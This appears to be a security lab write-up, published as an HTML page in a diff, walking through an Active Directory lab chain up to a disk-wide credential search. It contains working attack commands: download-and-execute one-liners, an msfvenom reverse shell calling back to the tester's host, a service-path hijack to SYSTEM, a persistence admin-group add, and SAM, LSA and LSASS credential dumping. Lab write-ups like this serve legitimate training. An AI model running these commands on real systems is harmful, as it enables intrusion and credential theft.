@@ -1,0 +1,1222 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Hacker Blueprint AD Chain: Crosslink - AD Lab · Multi-host Writeup · Akshit</title>
+<meta name="description" content="Hacker Blueprint AD Chain: Crosslink (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="theme-color" content="#030508">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://akshitsec.com/writeups/ad-chain-crosslink.html">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://akshitsec.com/writeups/ad-chain-crosslink.html">
+<meta property="og:title" content="Hacker Blueprint AD Chain: Crosslink - AD Lab · Multi-host Writeup · Akshit">
+<meta property="og:description" content="Hacker Blueprint AD Chain: Crosslink (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta property="og:image" content="https://akshitsec.com/assets/img/link-preview.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Hacker Blueprint AD Chain: Crosslink - AD Lab · Multi-host Writeup · Akshit">
+<meta name="twitter:description" content="Hacker Blueprint AD Chain: Crosslink (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="twitter:image" content="https://akshitsec.com/assets/img/link-preview.jpg">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="/assets/img/apple-touch-icon.png">
+<link rel="manifest" href="/site.webmanifest">
+<link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../assets/css/style.css">
+<link rel="stylesheet" href="../assets/css/writeup.css">
+</head>
+<body class="wu-page">
+<a class="skip-link" href="#main-content">Skip to content</a>
+<div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
+<div class="bg-glow" aria-hidden="true"></div>
+<div class="noise" aria-hidden="true"></div>
+
+<header class="topbar scrolled">
+  <div class="wrap">
+    <a class="brand" href="../index.html" aria-label="Akshit - home"><span class="logo">A</span>Akshit</a>
+    <a class="btn-sm wu-back" href="../index.html#writeups">← all writeups</a>
+  </div>
+</header>
+
+<main class="wu-wrap" id="main-content">
+  <header class="wu-head">
+    <p class="eyebrow">AD Lab · Multi-host · Windows · ~44 min read</p>
+    <h1>Hacker Blueprint AD Chain: Crosslink</h1>
+    <div class="wu-meta"><span class="wu-pill">Windows</span><span class="wu-pill cat">Active Directory</span></div>
+    <p class="wu-path">foothold client <span class="arr">→</span> service abuse → SYSTEM <span class="arr">→</span> pivot to internal subnet <span class="arr">→</span> NTLM relay <span class="arr">→</span> second client <span class="arr">→</span> Domain Controller</p>
+    <div class="tags"><span class="tag">Active Directory</span><span class="tag">Pivoting</span><span class="tag">Tunneling</span><span class="tag">NTLM Relay</span><span class="tag">Lateral Movement</span></div>
+    <p class="wu-note">Capture flags are redacted. Lab IPs are on private training VPN ranges.</p>
+  </header>
+
+  <div class="wu-grid">
+    <aside class="wu-toc" aria-label="Contents"><p>contents</p><div class="toc">
+<ul>
+<li><a href="#attack-chain">Attack Chain</a></li>
+<li><a href="#key-techniques-used">Key Techniques Used</a></li>
+<li><a href="#credentials-collected">Credentials Collected</a></li>
+</ul>
+</div>
+</aside>
+    <article class="wu-body">
+<blockquote>
+<p>Abuse trusted access, traverse isolated networks, and escalate across hidden infrastructure.</p>
+</blockquote>
+<p><strong>Tags:</strong> Pivoting, AD Enumeration, Port Scanning, Password Reuse, SMB Enumeration, OSCP Exam Strategy, NTLM Theft, NTLM Relay</p>
+<p><strong>Domain:</strong> <code>hack-academy.local</code>
+<strong>Hosts:</strong> CLIENT-1 <code>10.0.0.32</code> (external) / internal <code>10.0.2.26</code> · CLIENT-2 <code>10.0.2.27</code> · DC <code>10.0.2.100</code> · Kali <code>10.0.0.30</code>
+<strong>Internal subnet:</strong> <code>10.0.2.0/24</code> (reachable only through CLIENT-1)
+<strong>Starting credential:</strong> <code>eturner : Ya-Boy14</code>
+<strong>Lab:</strong> AD Chain_07 - a domain controller and two Windows clients (22 steps, ~2:31:58).</p>
+<hr />
+<h2 id="attack-chain">Attack Chain</h2>
+<h3 id="step-1-sweep-the-network-and-scan-the-client">Step 1: Sweep the Network and Scan the Client</h3>
+<p>The lab gives one range and one credential. A sweep of the range finds a single live host, a Windows client in the domain <code>hack-academy.local</code>, and the credential is valid on it at once. A full TCP scan of that host then lists the services we can work with: SMB, RDP, WinRM and the RPC ports that come with a domain joined machine.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd AD_CHAIN_7
+
+</code></pre>
+<p>Moves into the folder for this chain.
+<strong>Why:</strong> Scans, notes and downloaded share files of one chain stay together for the report.</p>
+<p><strong>Kali</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the folder and shows the credential file.
+<strong>Why:</strong> The lab leaves one file, and it is the only credential the chain starts with.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat starting_credentials.txt
+
+</code></pre>
+<p>Prints the starting credential.
+<strong>Why:</strong> Every step below authenticates with this account, so it is read once and kept in the notes file.</p>
+<p><strong>Kali</strong></p>
+<pre><code>ip route
+
+</code></pre>
+<p>Prints the routing table with the source address of our interface.
+<strong>Why:</strong> The address tells us which subnet we may sweep and what the target can reach back to.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.0/24
+
+</code></pre>
+<p>Sweeps the range over SMB with no credentials.
+<strong>Why:</strong> One sweep finds the live hosts and names the domain, and this range has only one host in it.</p>
+<p><strong>Kali</strong></p>
+<pre><code>nmap -v -p- -sV -sC -Pn 10.0.0.32 -oN nmap.log
+
+</code></pre>
+<p>Scans all TCP ports of the client with version and script probes, saving the output.
+<strong>Why:</strong> <code>-p-</code> finds the high RPC ports and WinRM, and <code>-Pn</code> skips the discovery step that a hardened host may block.</p>
+<blockquote>
+<p><strong>Tip:</strong> When only one host answers, scan it properly rather than sweeping more. A full port list on one host is worth more than an open port survey of a hundred.</p>
+</blockquote>
+<hr />
+<h3 id="step-2-confirm-the-credential-on-every-service">Step 2: Confirm the Credential on Every Service</h3>
+<p>The account is valid over WMI and RDP but refused by WinRM, so there is no remote shell yet and the way in is a desktop. That is the pattern to keep in mind for the rest of the chain: the account works, but only on some services of some hosts.</p>
+<p>Reading the saved scan again is not wasted time. It shows the RPC range and the WinRM port that the protocol checks just used, which is the map the later hosts are compared against.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec wmi 10.0.0.32 -u eturner -p 'Ya-Boy14'
+
+</code></pre>
+<p>Tests the credential over WMI and RPC.
+<strong>Why:</strong> WMI answers on a port that is open even when no shell service is available, so it shows how far the account reaches.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec winrm 10.0.0.32 -u eturner -p 'Ya-Boy14'
+
+</code></pre>
+<p>Tests WinRM for the same account.
+<strong>Why:</strong> WinRM would give a remote PowerShell session; the refusal means the account is not in the remote management group.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec rdp 10.0.0.32 -u eturner -p 'Ya-Boy14'
+
+</code></pre>
+<p>Tests RDP for the same account.
+<strong>Why:</strong> RDP is the interactive route and it answers, which makes a desktop the next step if a share yields nothing.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat nmap.log
+
+</code></pre>
+<p>Prints the saved port scan.
+<strong>Why:</strong> The scan shows which services the host really exposes, and it is the reference for every later host.</p>
+<blockquote>
+<p><strong>Tip:</strong> Write down which service accepted which account. On a chain with several hosts, that table is what stops you retrying the same pair on the same service.</p>
+</blockquote>
+<hr />
+<h3 id="step-3-spider-the-shares-and-read-what-it-finds">Step 3: Spider the Shares and Read What It Finds</h3>
+<p>The share listing shows two non-default shares next to the administrative ones: one for internal applications and one for IT support. A share like that is where a deployment script or a handover note lives, and a note often carries a password.</p>
+<p>The spider module walks both shares, downloads the small files and writes one index per host. Five files come back, three under IT support and two under internal applications, and the index lists the path and size of each so nothing has to be opened blind.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u eturner -p 'Ya-Boy14' --shares
+
+</code></pre>
+<p>Lists the shares the account can read on the client.
+<strong>Why:</strong> Two non-default shares are the only interesting thing the listing shows, and they become the target.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u eturner -p 'Ya-Boy14' --shares -M spider_plus -o DOWNLOAD_FLAG=True OUTPUT_FOLDER=.
+
+</code></pre>
+<p>Walks every readable share, downloads the files and writes a JSON index for the host.
+<strong>Why:</strong> The spider does in one command what clicking through a share does slowly, and the index keeps the original path of each file.</p>
+<p><strong>Kali</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the working folder.
+<strong>Why:</strong> The spider created a folder and an index file, and this shows the names it used.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat 10.0.0.32.json
+
+</code></pre>
+<p>Prints the index of the spider run.
+<strong>Why:</strong> The index names every file with its share and size, which is how we choose what to read first.</p>
+<blockquote>
+<p><strong>Tip:</strong> Read the index before the files. A file whose name mentions deploy, backup or credentials is worth opening first, and the sizes tell you which ones are notes rather than binaries.</p>
+</blockquote>
+<hr />
+<h3 id="step-4-read-the-deployment-script-for-credentials">Step 4: Read the Deployment Script for Credentials</h3>
+<p>The internal applications share holds two files: a readme and a deployment script. The readme is a plain description of the share and an address to contact for access, which is not an account: trying it as a user name fails at once.</p>
+<p>The deployment script is the find. It creates a service and hardcodes the account it runs as, with the password next to it, because the deployment has to authenticate to a file server. That is a second domain credential, and it is a service account, so it may have rights that a person does not.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd InternalApps &amp;&amp; ls
+
+</code></pre>
+<p>Changes into the share copy and lists it.
+<strong>Why:</strong> Two files, and only one of them can hold a credential, so the order is by name.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat readme.txt
+
+</code></pre>
+<p>Prints the readme of the share.
+<strong>Why:</strong> It describes the share and gives a contact address, which is worth trying as an account name only because it costs one line.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u it-support -p 'Ya-Boy14'
+
+</code></pre>
+<p>Tests the contact address as a user name with the password we hold.
+<strong>Why:</strong> The refusal closes that idea and saves us from building a spray around a name that is not an account.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat deploy.ps1
+
+</code></pre>
+<p>Prints the deployment script.
+<strong>Why:</strong> A deployment script has to authenticate somewhere, so it carries a credential, and here it carries the account and the password in clear.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cp starting_credentials.txt notes
+
+</code></pre>
+<p>Copies the credential file to a notes file.
+<strong>Why:</strong> The notes file is the growing record of the chain, and it starts from the credential the lab gave us.</p>
+<p><strong>Kali</strong></p>
+<pre><code>gedit notes
+
+</code></pre>
+<p>Opens the notes file for editing.
+<strong>Why:</strong> The new account and its password are written down next to the first one, with the host they work on.</p>
+<p><strong>Kali (gedit - pass file)</strong></p>
+<pre><code>eturner : Ya-Boy14
+svc_webapi : Andrew,3
+
+</code></pre>
+<p>The file holds the two credentials as user and password pairs.
+<strong>Why:</strong> Every later spray and login reads this file, so the credentials are typed once and reused by name.</p>
+<blockquote>
+<p><strong>Tip:</strong> A deployment script is a credential store. Read every script you find in a share before you spend time on a spray, because the account it uses is often the one with a service logon right.</p>
+</blockquote>
+<hr />
+<h3 id="step-5-read-the-it-support-notes">Step 5: Read the IT Support Notes</h3>
+<p>The second share holds three short notes. The backup schedule names a retired backup service account, which is a name to keep even though it is retired. The firewall note says outbound traffic is unrestricted and lists the three inbound ports, which explains why a reverse shell out of this host will work and why a bind shell from outside would not.</p>
+<p>The onboarding checklist is the useful one. It says new accounts get a temporary password made of a word and the current year, which turns a weak process into a small, precise guess list rather than a brute force.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd ../
+
+</code></pre>
+<p>Moves up one level in the download folder.
+<strong>Why:</strong> The two share folders sit side by side, so the next one is one level up.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd IT-Support
+
+</code></pre>
+<p>Changes into the IT support share copy.
+<strong>Why:</strong> This share had three files in the index, and all three are small notes.</p>
+<p><strong>Kali</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the three notes in the folder.
+<strong>Why:</strong> The names say what each one covers: a backup schedule, a firewall policy and an onboarding checklist.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat backup-schedule.txt
+
+</code></pre>
+<p>Prints the backup schedule.
+<strong>Why:</strong> It names the account the backups run as, which is a name to try later even if the note says it is retired.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat firewall-policy.txt
+
+</code></pre>
+<p>Prints the firewall policy.
+<strong>Why:</strong> Outbound allowed and three inbound ports is exactly the shape of access a reverse shell needs.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat onboarding-checklist.txt
+
+</code></pre>
+<p>Prints the onboarding checklist.
+<strong>Why:</strong> The temporary password pattern is written in the checklist, and a pattern is worth more than a wordlist for the accounts created this way.</p>
+<blockquote>
+<p><strong>Tip:</strong> Notes about process are as good as notes about passwords. A password policy described in a checklist turns into a short list you can test in a minute.</p>
+</blockquote>
+<hr />
+<h3 id="step-6-log-in-as-the-service-account">Step 6: Log in as the Service Account</h3>
+<p>The notes file is printed to have the pair in front of us, then the service account is tested on every service. It is valid over SMB, WMI and RDP, and over WinRM it returns an administrative result, which is the difference from the first account: this one is in the remote management group on the client.</p>
+<p>The remote shell opens with the account in its own profile, and from here the machine can be examined without a desktop.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat notes
+
+</code></pre>
+<p>Prints the notes file with both credentials.
+<strong>Why:</strong> The pair is read from the file so the password with a comma in it is not retyped by hand.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u svc_webapi -p 'Andrew,3'
+
+</code></pre>
+<p>Tests the service account over SMB.
+<strong>Why:</strong> A valid answer is the base, and it confirms the credential from the script really works on the host.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u svc_webapi -p 'Andrew,3' --shares
+
+</code></pre>
+<p>Lists the shares as the service account.
+<strong>Why:</strong> The same shares as before, but this account may have more rights on them, which matters later.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec wmi 10.0.0.32 -u svc_webapi -p 'Andrew,3'
+
+</code></pre>
+<p>Tests the service account over WMI.
+<strong>Why:</strong> WMI answers even when no shell service is open, so it shows the account can run commands remotely.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec rdp 10.0.0.32 -u svc_webapi -p 'Andrew,3'
+
+</code></pre>
+<p>Tests the service account over RDP.
+<strong>Why:</strong> RDP is the fallback route and it answers, which is worth knowing before the shell attempt.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec winrm 10.0.0.32 -u svc_webapi -p 'Andrew,3'
+
+</code></pre>
+<p>Tests the service account over WinRM.
+<strong>Why:</strong> An administrative WinRM result means a remote PowerShell session with full control of the host.</p>
+<p><strong>Kali</strong></p>
+<pre><code>evil-winrm -i 10.0.0.32 -u svc_webapi -p 'Andrew,3'
+
+</code></pre>
+<p>Opens the remote PowerShell session as the service account.
+<strong>Why:</strong> The session is the working shell for the rest of the host work, and it carries the administrative rights the WinRM check reported.</p>
+<blockquote>
+<p><strong>Tip:</strong> A service account is often in the remote management group because services need to be administered remotely. Test WinRM first with any account whose name ends in <code>svc</code>.</p>
+</blockquote>
+<hr />
+<h3 id="step-7-find-the-second-network-card">Step 7: Find the Second Network Card</h3>
+<p>The address listing in the new session shows two adapters: the one we came in on, and a second one on a subnet we have never seen. The listener list confirms the same picture from the other direction, because the host has a listener bound to the second address and nothing else on it.</p>
+<p>On our side the tool folder is prepared: the privilege scripts are published with a plain web server, and our own address is confirmed so the target can pull from it.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>ipconfig
+
+</code></pre>
+<p>Prints both adapters and their addresses.
+<strong>Why:</strong> A second adapter on a different subnet is the signal that the machine sits between two networks and can be used as a pivot.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cd /opt/tools/
+
+</code></pre>
+<p>Moves to the privilege escalation tools.
+<strong>Why:</strong> The tools are served from this folder, and it already holds everything the Windows hosts need.</p>
+<p><strong>Kali</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the tools in the folder.
+<strong>Why:</strong> Seeing the names avoids a failed download later, when the target reports a missing file.</p>
+<p><strong>Kali</strong></p>
+<pre><code>ip a
+
+</code></pre>
+<p>Prints our interfaces and addresses.
+<strong>Why:</strong> The target downloads from us, so our own address on the shared network has to be confirmed.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>ipconfig
+
+</code></pre>
+<p>Prints the adapters again from the target.
+<strong>Why:</strong> The same two subnets, read inside the session, confirm which one our machine can reach and which one it cannot.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>netstat -ano | findstr /i listen
+
+</code></pre>
+<p>Lists the listening sockets with the owning process ids.
+<strong>Why:</strong> The listeners on the second address show the host serves traffic on that network, which is what a pivot needs.</p>
+<blockquote>
+<p><strong>Tip:</strong> Two adapters on one host is the cheapest pivot you will ever get. Read the second subnet from the host, not from your own routing table, because your table will not have it.</p>
+</blockquote>
+<hr />
+<h3 id="step-8-run-the-privilege-checks-on-the-client">Step 8: Run the Privilege Checks on the Client</h3>
+<p>The host is staged with the two checkers. The first download has to be repeated with the basic parsing switch, because the web client falls back to an old engine that is not available on the host, and the plain download writes the script to disk where the second attempt runs it from the file system.</p>
+<p>The checks report nothing critical about patches or registry settings, which keeps the focus on services. That is where the next step goes, and the service name comes from the deployment script we read in the share.</p>
+<p><strong>Kali</strong></p>
+<pre><code>python3 -m http.server 80
+
+</code></pre>
+<p>Serves the tool folder over HTTP on port 80.
+<strong>Why:</strong> The target fetches the scripts from us, and one server serves every tool in the folder.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>wget 10.0.0.30/PowerUp.ps1 -o PowerUp.ps1
+
+</code></pre>
+<p>Downloads the first script into the tasks folder.
+<strong>Why:</strong> Saving the file first makes the next runs repeatable, and the tasks folder is writable for every user.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the folder to confirm the download.
+<strong>Why:</strong> The size check is the simplest proof that the file arrived whole.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>wget -useb 10.0.0.30/PowerUp.ps1|iex;Invoke-AllChecks
+
+</code></pre>
+<p>Downloads the script again with basic parsing and runs every check in memory.
+<strong>Why:</strong> The basic parsing switch avoids the old web engine, and running from memory leaves no second copy on disk.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>wget -useb 10.0.0.30/PrivescCheck.ps1|iex;Invoke-PrivescCheck
+
+</code></pre>
+<p>Downloads the second checker and runs its full list of checks.
+<strong>Why:</strong> A second tool reads the same system differently and reports service, task and credential findings the first one skips.</p>
+<blockquote>
+<p><strong>Tip:</strong> The old web engine error is common on server images. Add the basic parsing switch, or download the file first and run it from disk.</p>
+</blockquote>
+<hr />
+<h3 id="step-9-repoint-the-web-api-service-at-our-shell">Step 9: Repoint the Web API Service at Our Shell</h3>
+<p>The deployment script said the service is called <code>WebAPISvc</code>, and that name is wrong: three attempts fail with the service does not exist error. The real name is one word longer (<code>WebAPIService</code>), and the query proves it as soon as the right name is used.</p>
+<p>The configuration matters more than the state. The service starts on demand and runs as the local system account, and our account is an administrator on the host, so the binary path can be changed. The payload is built for our address and the port the listener will use, it is downloaded into the tasks folder, and the service is pointed at it. Starting the service runs the payload as system, and the identity check on the listener confirms it.</p>
+<p><strong>Kali</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the tools and the payload in the folder.
+<strong>Why:</strong> The folder holds the scripts and the payload, and the listing confirms the payload exists after the build.</p>
+<p><strong>Kali</strong></p>
+<pre><code>msfvenom -p windows/x64/shell_reverse_tcp -a x64 --platform windows LHOST=10.0.0.30 LPORT=443 -f exe &gt; shell.exe
+
+</code></pre>
+<p>Builds a 64-bit reverse shell executable that calls back to us on port 443.
+<strong>Why:</strong> The executable is what the service will run, and the port has to match the listener exactly.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>wget -useb 10.0.0.30/shell.exe -o shell.exe
+
+</code></pre>
+<p>Downloads the payload into the tasks folder.
+<strong>Why:</strong> The service binary path has to point at a file the target can read, and the tasks folder is writable.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the folder to confirm the payload and its size.
+<strong>Why:</strong> The size is the same as the build output, which proves the download completed.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>sc.exe config WebAPIService binpath= &quot;C:\windows\tasks\shell.exe&quot;
+
+</code></pre>
+<p>Changes the binary path of the service to our payload.
+<strong>Why:</strong> An administrator on the host may change the configuration of a service, and this one runs as system.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>sc.exe query WebAPIService
+
+</code></pre>
+<p>Prints the state of the service.
+<strong>Why:</strong> The service is stopped, so nothing runs until we start it, which keeps the timing under control.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>sc.exe qc WebAPIService
+
+</code></pre>
+<p>Prints the configuration, including the new path and the account.
+<strong>Why:</strong> The query confirms both the path we set and the system account that will run it.</p>
+<p><strong>Kali</strong></p>
+<pre><code>rlwrap nc -lvnp 443
+
+</code></pre>
+<p>Starts a listener on the port in the payload.
+<strong>Why:</strong> The service starts our binary, which connects out, so the listener has to be ready first.</p>
+<p><strong>CLIENT-1 (WinRM)</strong></p>
+<pre><code>sc.exe start WebAPIService
+
+</code></pre>
+<p>Starts the service, which launches the payload.
+<strong>Why:</strong> The service manager starts our process as the system account, and the callback lands on the listener.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>whoami
+
+</code></pre>
+<p>Prints the identity of the reverse shell.
+<strong>Why:</strong> The answer is the local system account, which is the escalation the service configuration allowed.</p>
+<blockquote>
+<p><strong>Tip:</strong> Read the real service name from the registry or the service list, not from a script. A script that names a service can be out of date, and a wrong name looks exactly like a missing service.</p>
+</blockquote>
+<hr />
+<h3 id="step-10-make-the-account-an-admin-and-dump-secrets">Step 10: Make the Account an Admin and Dump Secrets</h3>
+<p>A shell as system is powerful but it dies with the process, so the service account is added to the local administrators first. That keeps administrative access over the network after the payload is gone, and the next check confirms it with an administrative result on the host.</p>
+<p>Three stores are then read with the account: the local hashes, the logon process memory, and the LSA secrets. The local hashes belong to the machine, and the LSA secrets hold the machine account keys and the cached domain logons. Here the cache is empty of new users, which tells us the next identity has to come from somewhere else on the host.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>net localgroup administrators svc_webapi /add
+
+</code></pre>
+<p>Adds the service account to the local administrators group.
+<strong>Why:</strong> A group membership survives the shell and gives administrative access over the network without the payload.</p>
+<p><strong>Kali</strong></p>
+<pre><code>cat notes
+
+</code></pre>
+<p>Prints the notes file with the two credentials.
+<strong>Why:</strong> The record is checked before the dump, so the report has the accounts in order.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u svc_webapi -p 'Andrew,3'
+
+</code></pre>
+<p>Tests the service account after the group change.
+<strong>Why:</strong> The administrative result on the host is the proof that the membership took effect.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u svc_webapi -p 'Andrew,3' --sam
+
+</code></pre>
+<p>Dumps the local SAM hashes from the host.
+<strong>Why:</strong> Local hashes matter on other machines that reuse a local administrator password.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u svc_webapi -p 'Andrew,3' -M lsassy
+
+</code></pre>
+<p>Runs a module that looks for credentials in the logon process memory.
+<strong>Why:</strong> A module run costs a second and sometimes finds plain text the registry stores do not keep.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u svc_webapi -p 'Andrew,3' -M nanodump
+
+</code></pre>
+<p>Dumps the memory of the logon process to a file and downloads it.
+<strong>Why:</strong> The dump is kept for offline analysis when a module finds nothing.</p>
+<p><strong>Kali</strong></p>
+<pre><code>netexec smb 10.0.0.32 -u svc_webapi -p 'Andrew,3' --lsa
+
+</code></pre>
+<p>Dumps the LSA secrets from the host.
+<strong>Why:</strong> The cached domain logons are here, and an empty cache is itself the answer to where the next account comes from.</p>
+<blockquote>
+<p><strong>Tip:</strong> Always leave a group membership behind when you have system. A reverse shell is one crash away from gone, and a local administrator is not.</p>
+</blockquote>
+<hr />
+<h3 id="step-11-enumerate-the-host-from-the-system-shell">Step 11: Enumerate the Host from the System Shell</h3>
+<p>The reverse shell lands in a command prompt, where the first command fails because it is not a shell built in. Starting PowerShell from it gives a usable session, and the root listing shows two folders that a default install does not have: one for services and one for shares.</p>
+<p>The recycle bin is examined because deleted files sometimes hold a configuration a user removed by hand. The folder needs quotes around its name, because the dollar sign otherwise starts a variable, and the forced listing then shows one hidden folder per account. Both are empty or hold only the desktop settings file, so the recycling is a dead end.</p>
+<p>The local account list and the domain account list are the last thing here. The domain list holds several service accounts, and those names are what the next search is built around.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Runs the listing command that a command prompt does not have.
+<strong>Why:</strong> The failure is worth seeing once: the shell is a command prompt, so the Unix style listing has to wait for PowerShell.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>powershell
+
+</code></pre>
+<p>Starts PowerShell from the command prompt.
+<strong>Why:</strong> PowerShell gives the object pipeline the next steps need, and it is installed on every Windows host.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>ls
+
+</code></pre>
+<p>Lists the root of the system drive.
+<strong>Why:</strong> Two folders that a default install does not create stand out and tell us where the application files live.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>cd '$Recycle.Bin'
+
+</code></pre>
+<p>Changes into the recycle bin folder.
+<strong>Why:</strong> The name needs single quotes, because the dollar sign would otherwise be read as the start of a variable.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>whoami /all
+
+</code></pre>
+<p>Prints the groups of the system account.
+<strong>Why:</strong> The administrator group in the token confirms the shell really is the highest account on the host.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>ls -force
+
+</code></pre>
+<p>Lists the recycle bin including hidden items.
+<strong>Why:</strong> The recycle bin hides one folder per account, and the plain listing shows none of them.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>net users
+
+</code></pre>
+<p>Prints the local accounts of the host.
+<strong>Why:</strong> A local account with a reused password is a way onto other machines, so the local list is worth reading.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>net users /domain
+
+</code></pre>
+<p>Asks the controller for the domain account list.
+<strong>Why:</strong> The domain list names every service account, and those names become the search terms for the next step.</p>
+<blockquote>
+<p><strong>Tip:</strong> Quote any path that contains a dollar sign. PowerShell expands it as a variable and either fails or silently points at a folder that does not exist.</p>
+</blockquote>
+<hr />
+<h3 id="step-12-search-the-disk-for-the-account-names">Step 12: Search the Disk for the Account Names</h3>
+<p>The domain list is trimmed to the accounts that matter, one name per line, and the names are turned into a comma separated list in quotes so they can be pasted into a search pattern. That file is worth keeping, because the same pattern is used on every host.</p>
+<p>The search covers the whole disk, skips the Windows folder, and looks inside configuration, script, log and key files for a password keyword or one of the account names. The first run drowns the screen, because application data holds thousands of localisation files. Each run adds one exclusion, and after four passes the output is two lines: a configuration file with a service account name and the deployment script we already read.</p>
+<p><strong>Kali (gedit - users file)</strong></p>
+<pre><code>Administrator
+kpatel
+svc_legacy
+svc_update
+eturner
+svc_monitor
+svc_webapi
+svc_admin
+svc_reports
+
+</code></pre>
+<p>The file <code>users</code> holds the account names that matter, one per line.
+<strong>Why:</strong> The names come from the domain listing, and the file is the input for the pattern that is built next.</p>
+<p><strong>Kali</strong></p>
+<pre><code>paste -sd, users | sed 's/[^,]*/&quot;&amp;&quot;/g'
+
+</code></pre>
+<p>Turns the name list into a quoted comma separated list.
+<strong>Why:</strong> The pattern for the search is a list of quoted names, and building it by hand invites a typo.</p>
+<p><strong>CLIENT-1 (SYSTEM)</strong></p>
+<pre><code>Get-ChildItem -Path C:\ -Recurse -Force -Include *.config,*.ini,*.xml,*.bak,*.txt,*.ps1,*.log,*.json,*.yml,*.yaml,*.env,*.cs,*.vb,*.vbs,*.key,*.pem,*.crt,*.rdp,*.kdbx -File -ErrorAction SilentlyContinue | Where-Object { $_.FullName -notmatch '(C:\\Windows|C:\\Program Files\\WindowsApps|C:\\ProgramData\\Microsoft\\Windows|C:\\Users\\All Users\\Microsoft|C:\\Users\\Nick\\)' } | Select-String -Pattern &quot;pwd=&quot;, &quot;password=&quot;, &quot;username=&quot;, &quot;user=&quot;, &quot;pass=&quot;, &quot;Administrator&quot;,&quot;kpatel&quot;,&quot;svc_legacy&quot;,&quot;svc_update&quot;,&quot;eturner&quot;,&quot;svc_monitor&quot;,&quot;svc_webapi&quot;,&quot;svc_admin&quot;,&quot;svc_reports&quot;
+
+</code></pre>
